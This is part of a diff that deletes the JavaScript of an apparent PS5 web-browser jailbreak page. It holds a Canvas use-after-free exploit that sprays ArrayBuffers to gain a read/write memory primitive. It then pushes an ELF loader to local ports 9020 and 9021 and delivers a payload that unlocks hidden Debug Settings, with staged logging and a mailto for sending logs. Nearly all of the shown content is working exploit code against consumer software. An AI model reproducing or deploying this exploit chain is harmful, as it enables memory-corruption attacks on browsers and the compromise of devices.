-    log(now() + " [INF] re-set 32-elem dash through dangling ctx", "#9ca3af");
-
-    var hit = -1;
-    for (var i = 0; i < AB.length && hit < 0; i++){
-      for (var j = 0; j < 32; j++){
-        if (Math.abs(AB[i].f32[j] - (j + 1.5)) < 0.01){ hit = i; break; }
-      }
-      if (hit < 0 && AB[i].u8[0] !== 0xDE){
-        log(now() + " [INF] AB[" + i + "] byte0 mutated: 0x" + AB[i].u8[0].toString(16), "#9ca3af");
-      }
-    }
-    if (hit < 0){ log(now() + " [ERR] vector buffer not reclaimed by the spray this run", "#f87171"); setStage(1, 'fail'); return false; }
-    log(now() + " [OK ] AB[" + hit + "] holds lineDash floats \u2014 vector buffer reclaimed", "#4ade80");
-
-    // dump non-pattern qwords (real pointer evidence)
-    var hu = AB[hit].u8, dumped = 0;
-    for (var off = 0; off < 128 && dumped < 6; off += 8){
-      var h = ''; for (var k = 7; k >= 0; k--) h += ('0' + hu[off + k].toString(16)).slice(-2);
-      if (h.indexOf('bebebebe') !== 0){
-        log(now() + " [INF]   [0x" + off.toString(16) + "] " + h, "#9ca3af");
-        dumped++;
-      }
-    }
-
-    AB[hit].f32[0] = 999.0;
-    var rd2 = d.getLineDash();
-    var dir1 = !!(rd2 && rd2.length && Math.abs(rd2[0] - 999.0) < 0.01);
-    log(now() + " [INF] AB write 999.0 \u2192 dash[0]=" + (rd2 && rd2.length ? rd2[0] : 'n/a'), "#9ca3af");
-    var big2 = []; for (var i = 0; i < 32; i++) big2.push(777 + i);
-    d.setLineDash(big2);
-    var dir2 = Math.abs(AB[hit].f32[0] - 777) < 0.01;
-    log(now() + " [INF] dash write 777 \u2192 AB f32[0]=" + AB[hit].f32[0], "#9ca3af");
-
-    if (dir1 && dir2){
-      log(now() + " [OK ] bidirectional vector R/W CONFIRMED \u2014 userland primitive active", "#4ade80");
-      setStage(1, 'ok');
-      return true;
-    }
-    log(now() + " [ERR] R/W verification failed (AB\u2192dash=" + (dir1 ? 'ok' : 'no') + ", dash\u2192AB=" + (dir2 ? 'ok' : 'no') + ")", "#f87171");
-    setStage(1, 'fail');
-    return false;
-  } catch(e){
-    if (isMemErr(e)) noteMemErr(1, e);
-    else log(now() + " [ERR] vector phase threw: " + errMsg(e), "#f87171");
-    setStage(1, 'fail');
-    return false;
-  }
-}
-
-/* ---------------- Stage 2: ELF loader bootstrapping ----------------
-   Probe127.0.0.1:9020 for a kernel binloader and push elfldr through the
-   HTTP ?uri= channel when the listener speaks HTTP. Retail 14.23 has no
-   public kernel chain, so that path is reported as unavailable, not faked. */
-async function stage2Bootstrap(){
-  setStage(2, 'run');
-  log(now() + " [INF] --- Stage 2: ELF loader bootstrapping ---", "#9ca3af");
-  log(now() + " [INF] kernel-loader path: retail 14.23 has no public kernel chain \u2014 chain push unavailable (reported, not faked)", "#9ca3af");
-  state.bootstrapPending = false;
-
-  log(now() + " [INF] probing 127.0.0.1:9020 for an existing binloader...", "#9ca3af");
-  var p = await probePort(9020, 2500);
-  if (p.kind === 'refused'){
-    log(now() + " [ERR] 9020: " + (p.msg || 'no response') + " \u2014 no kernel binloader listening", "#f87171");
-    log(now() + " [INF] continuing \u2014 stage 3 checks whether elfldr is already serving on 9021", "#9ca3af");
-    setStage(2, 'fail', 'no binloader on 9020');
-    return false;
-  }
-  if (p.kind === 'held') log(now() + " [WRN] 9020: accepted, held without an HTTP reply \u2014 raw (non-HTTP) listener", "#facc15");
-  if (p.kind === 'open') log(now() + " [INF] 9020: port answered at HTTP level", "#9ca3af");
-
-  var target = 'http://127.0.0.1:9020/?uri=' + encodeURIComponent(ELFLDR_URL);
-  log(now() + " [INF] pushing elfldr via uri channel: GET " + target, "#9ca3af");
-  state.bootstrapPending = true;
-  try {
-    var r = await fetchTimeout(target, 8000, { cache: 'no-store' });
-    var body = '';
-    try { body = await r.text(); } catch(e){}
-    log(now() + " [INF] 9020 reply: HTTP " + r.status + " | body: " + (body.slice(0, 200) || '(empty)'), "#9ca3af");
-    if (body.indexOf('[elfldr.elf]') >= 0 || (r.status === 200 && body.trim() === '')){
-      log(now() + " [OK ] uri push accepted \u2014 elfldr payload dispatched, waiting for :9021 bind", "#4ade80");
-      setStage(2, 'ok');
-      return true;
-    }
-    if (/error|unknown/i.test(body)){
-      log(now() + " [ERR] 9020 rejected the push: " + body.trim().split('\n')[0], "#f87171");
-      setStage(2, 'fail');
-      return false;
-    }
-    log(now() + " [WRN] 9020 answered but acceptance unverifiable \u2014 stage 3 will decide", "#facc15");
-    setStage(2, 'fail');
-    return false;
-  } catch(e){
-    if (e && e.name === 'AbortError'){
-      log(now() + " [WRN] no HTTP reply within 8s \u2014 listener is not HTTP-aware; elfldr not dispatched", "#facc15");
-      log(now() + " [INF] a raw binloader only accepts raw TCP ELF \u2014 the browser cannot send that; needs kernel path or HTTP loader", "#9ca3af");
-    } else {
-      log(now() + " [ERR] uri push failed: " + errMsg(e), "#f87171");
-      logMixedHint(e);
-    }
-    setStage(2, 'fail');
-    return false;
-  }
-}
-
-/* ---------------- Stage 3: ELF loader listening on 9021 ----------------
-   Real fetch to127.0.0.1:9021. elfldr answers a bare GET with its
-   "[elfldr.elf] ..." banner and CORS *, so a banner match = serving. */
-async function stage3Probe(){
-  setStage(3, 'run');
-  log(now() + " [INF] --- Stage 3: ELF loader on port 9021 ---", "#9ca3af");
-  var tries = state.bootstrapPending ? 6 : 1;
-  for (var i = 1; i <= tries; i++){
-    if (state.stopFlag){ log(now() + " [WRN] stopped by user", "#facc15"); setStage(3, 'blocked'); return false; }
-    try {
-      var r = await fetchTimeout('http://127.0.0.1:9021/', 3000, { cache: 'no-store' });
-      var body = '';
-      try { body = await r.text(); } catch(e){}
-      log(now() + " [INF] 9021 reply: HTTP " + r.status + " | body: " + (body.trim().slice(0, 200) || '(empty)'), "#9ca3af");
-      if (body.indexOf('[elfldr.elf]') >= 0){
-        log(now() + " [OK ] elfldr serving on 9021 \u2014 banner matched", "#4ade80");
-        setStage(3, 'ok');
-        return true;
-      }
-      log(now() + " [ERR] 9021 answered but no elfldr banner \u2014 unexpected service", "#f87171");
-      setStage(3, 'fail');
-      return false;
-    } catch(e){
-      log(now() + " [INF] 9021 attempt " + i + "/" + tries + ": " + errMsg(e), "#9ca3af");
-      logMixedHint(e);
-      if (i < tries) await sleep(1500);
-      else { log(now() + " [ERR] 9021 not reachable \u2014 elfldr not listening", "#f87171"); setStage(3, 'fail'); return false; }
-    }
-  }
-  return false;
-}
-
-/* ---------------- Stage 4: hidden Debug Settings ----------------
-   Deliver the payload through elfldr's documented ?uri= channel with pipe=0
-   (bounded response), then report elfldr's reply verbatim. The menu state is
-   not observable from the browser and the log says so. */
-async function stage4DebugSettings(stage3Ok){
-  setStage(4, 'run');
-  log(now() + " [INF] --- Stage 4: hidden Debug Settings ---", "#9ca3af");
-  if (!stage3Ok){
-    log(now() + " [BLOCKED] elfldr not serving on 9021 \u2014 payload delivery impossible this run", "#facc15");
-    setStage(4, 'blocked', 'depends on stage 3');
-    return false;
-  }
-  var uri = DEBUG_SETTINGS_PAYLOAD_URI;
-  if (uri.indexOf('?') < 0) uri += '?pipe=0';   // pipe=0: no payload stdout in the response (no hung fetch)
-  var target = 'http://127.0.0.1:9021/?uri=' + encodeURIComponent(uri);
-  log(now() + " [INF] delivering payload: GET " + target, "#9ca3af");
-  try {
-    var r = await fetchTimeout(target, 20000, { cache: 'no-store' });
-    var body = '';
-    try { body = await r.text(); } catch(e){}
-    log(now() + " [INF] elfldr reply: HTTP " + r.status + " | body: " + (body.trim() || '(empty \u2014 no error reported)'), "#9ca3af");
-    if (body.indexOf('Error reading HTTP') >= 0 || body.indexOf('Error reading URI') >= 0){
-      log(now() + " [ERR] console could not fetch the payload URI (missing file / network)", "#f87171");
-      setStage(4, 'fail');
-      return false;
-    }
-    if (body.indexOf('Error spawning') >= 0){
-      log(now() + " [ERR] elfldr failed to spawn the payload", "#f87171");
-      setStage(4, 'fail');
-      return false;
-    }
-    if (body.indexOf('Unknown payload') >= 0){
-      log(now() + " [ERR] elfldr: unknown payload format", "#f87171");
-      setStage(4, 'fail');
-      return false;
-    }
-    log(now() + " [OK ] payload accepted and spawned by elfldr (no error reported)", "#4ade80");
-    log(now() + " [INF] menu state is not observable from the browser \u2014 check \u2605 Debug Settings at the bottom of Settings", "#9ca3af");
-    setStage(4, 'ok');
-    return true;
-  } catch(e){
-    if (e && e.name === 'AbortError'){
-      log(now() + " [WRN] no reply within 20s \u2014 console-side payload fetch may still be running", "#facc15");
-    } else {
-      log(now() + " [ERR] delivery fetch failed: " + errMsg(e), "#f87171");
-      logMixedHint(e);
-    }
-    setStage(4, 'fail');
-    return false;
-  }
-}
-
-/* ---------------- orchestration ---------------- */
-
-async function runOneAttempt(){
-  if (state.running){ log(now() + " [WRN] run already in progress", "#facc15"); return; }
-  state.running = true; state.stopFlag = false;
-  state.attempts++;
-  state.lastAttemptErrors = 0;
-  state.memPressure = false;
-  setRunPhase('running');
-  flushLogs();
-  resetStages();
-  updateRate();
-  log(now() + " [WRN] === Attempt " + state.attempts + " started (single attempt: stages 1-4) ===", "#facc15");
-  log(now() + " [INF] UA: " + navigator.userAgent, "#9ca3af");
-  log(now() + " [INF] Platform: " + navigator.platform + " | Lang: " + navigator.language, "#9ca3af");
-
-  // notification debug test (real, inside the attempt)
-  await notificationDebugTest(state.attempts);
-
-  var results = [false, false, false, false];
-  var fns = [stage1BrowserExploit, stage2Bootstrap, stage3Probe, function(){ return stage4DebugSettings(results[2]); }];
-  for (var s = 0; s < 4; s++){
-    if (state.stopFlag){
-      log(now() + " [WRN] stopped \u2014 skipping remaining stages", "#facc15");
-      setStage(s + 1, 'blocked', 'stopped by user');
-      continue;
-    }
-    try {
-      results[s] = await fns[s]();
-    } catch(e){
-      log(now() + " [ERR] stage " + (s + 1) + " threw: " + errMsg(e), "#f87171");
-      setStage(s + 1, 'fail');
-      results[s] = false;
-    }
-  }
-
-  var oks = 0;
-  for (var i = 0; i < 4; i++) if (results[i]) oks++;
-  state.stageOks += oks;
-  log(now() + " [INF] stages OK this attempt: " + oks + "/4", "#9ca3af");
-  // honest verdicts — no faked success, no silent failure
-  if (results[0]) log(now() + " [OK ] userland level achieved: browser primitive active on 14.23", "#4ade80");
-  else if (state.memPressure) log(now() + " [WRN] userland primitive NOT reached this run \u2014 system memory pressure stopped stage 1 (close other apps, reload, run again)", "#facc15");
-  else log(now() + " [WRN] userland primitive NOT reached this run \u2014 see stage 1 lines above", "#facc15");
-  if (oks < 4) log(now() + " [INF] escalation level: " + oks + "/4 " + (state.memPressure ? "(memory pressure present)" : ""), "#9ca3af");
-  if (results[0] && !results[3]) log(now() + " [INF] userland level achieved; kernel escalation unavailable on retail 14.23 (expected)", "#9ca3af");
-  log(now() + " [OK ] === Attempt " + state.attempts + " completed ===", "#4ade80");
-
-  updateRate();
-  collectLogs();
-  renderLogsBox();
-  setRunPhase('done');
-  flushLogs();
-  state.running = false;
-}
-
-async function startJailbreak(){
-  if (!isPS5Web()){ log(now() + " [ERR] Not running on PS5 web browser", "#f87171"); return; }
-  log(now() + " [WRN] PS button pressed \u2014 pipeline starting (single attempt)", "#facc15");
-  $('initial-screen').style.display = 'none';
-  $('exploit-main-screen').style.display = 'flex';
-  $('autoJbTempStop').style.display = 'flex';
-  log(now() + " [WRN] Pipeline started (single attempt)", "#facc15");
-  await runOneAttempt();
-  $('autoJbTempStop').style.display = 'none';
-}
-
-function stopJailbreak(){
-  state.stopFlag = true;
-  log(now() + " [ERR] Stop requested by user", "#f87171");
-}
-
-function clearLogs(){
-  state.logs = [];
-  consoleEl.innerHTML = '<center>--</center>';
-  try { localStorage.removeItem('ps5jb_logs'); } catch(e){}
-  log(now() + " [WRN] Logs cleared", "#facc15");
-}
-function collectLogs(){
-  try {
-    var stored = JSON.parse(localStorage.getItem('ps5jb_logs') || '[]');
-    var combined = stored.concat(state.logs);
-    var seen = {}; var out = [];
-    combined.forEach(function(l){ if (!seen[l]){ seen[l]=1; out.push(l); } });
-    state.logs = out;
-    log(now() + " [OK ] Collected " + out.length + " log lines", "#4ade80");
-    renderLogsBox();
-  } catch(e){ log(now() + " [ERR] Collect error: " + e.message, "#f87171"); }
-}
-function renderLogsBox(){
-  var box = $('logsBox');
-  if (box) box.value = state.logs.join("\n");
-}
-function copyLogs(){
-  collectLogs();
-  renderLogsBox();
-  var box = $('logsBox');
-  try {
-    box.select();
-    document.execCommand('copy');
-    $('sendStatus').textContent = "Logs copied to clipboard. Paste them to Elena.";
-    $('sendStatus').style.color = "#4ade80";
-  } catch(e){
-    $('sendStatus').textContent = "Copy failed: " + e.message + ". Select manually.";
-    $('sendStatus').style.color = "#f87171";
-  }
-}
-function sendLogsToElena(){
-  collectLogs();
-  renderLogsBox();
-  var text = state.logs.join("\n");
-  try { navigator.clipboard.writeText(text); } catch(e){}
-  var subject = encodeURIComponent("PS5 jailbreak logs");
-  var body = encodeURIComponent(text.slice(0, 1800));
-  window.location.href = "mailto:?subject=" + subject + "&body=" + body;
-  $('sendStatus').textContent = "Prepared logs (" + state.logs.length + " lines). Copied + mailto opened; paste to Elena if needed.";
-  $('sendStatus').style.color = "#4ade80";
-}
-
-// Init
-(function init(){
-  if (!isPS5Web()){
-    document.body.innerHTML = '<div style="display:flex;align-items:center;justify-content:center;min-height:100vh;background:#111827;color:#f87171;font-family:system-ui;font-size:20px;text-align:center;padding:24px;">This page only works on the PS5 web browser.<br><span style="color:#9ca3af;font-size:14px;">Open it in the PlayStation 5 browser.</span></div>';
-    return;
-  }
-  try {
-    var stored = JSON.parse(localStorage.getItem('ps5jb_logs') || '[]');
-    if (stored.length){
-      state.logs = stored;
-      consoleEl.innerHTML = '';
-      stored.forEach(function(l){ var s=document.createElement('span'); s.textContent=l+'\n'; consoleEl.appendChild(s); });
-    }
-  } catch(e){}
-  renderLogsBox();
-  try {
-    if (localStorage.getItem('ps5jb_phase') === 'running'){
-      log(now() + " [WRN] last run never finished \u2014 page reloaded or browser was killed (crash or system memory error)", "#facc15");
-      setRunPhase('interrupted');
-      flushLogs();
-    }
-  } catch(e){}
-  updateNotifDebug();
-  var ua = navigator.userAgent;
-  var m = ua.match(/PlayStation 5\/([\d\.]+)/);
-  if (m) $('PS4FW').textContent = "PS5 firmware: " + m[1];
-  else if (ua.indexOf('14.23') >= 0) $('PS4FW').textContent = "PS5 firmware: 14.23 (from UA)";
-  else $('PS4FW').textContent = "PS5 (firmware unknown from UA)";
-  log(now() + " [WRN] PS5 WebKitty 14.23 pipeline ready (Canvas UAF \u2192 elfldr :9021 \u2192 Debug Settings)", "#facc15");
-  log(now() + " [INF] Press the PS button to start", "#9ca3af");
-  updateRate();
-})();
-</script>
 </body>
 </html>
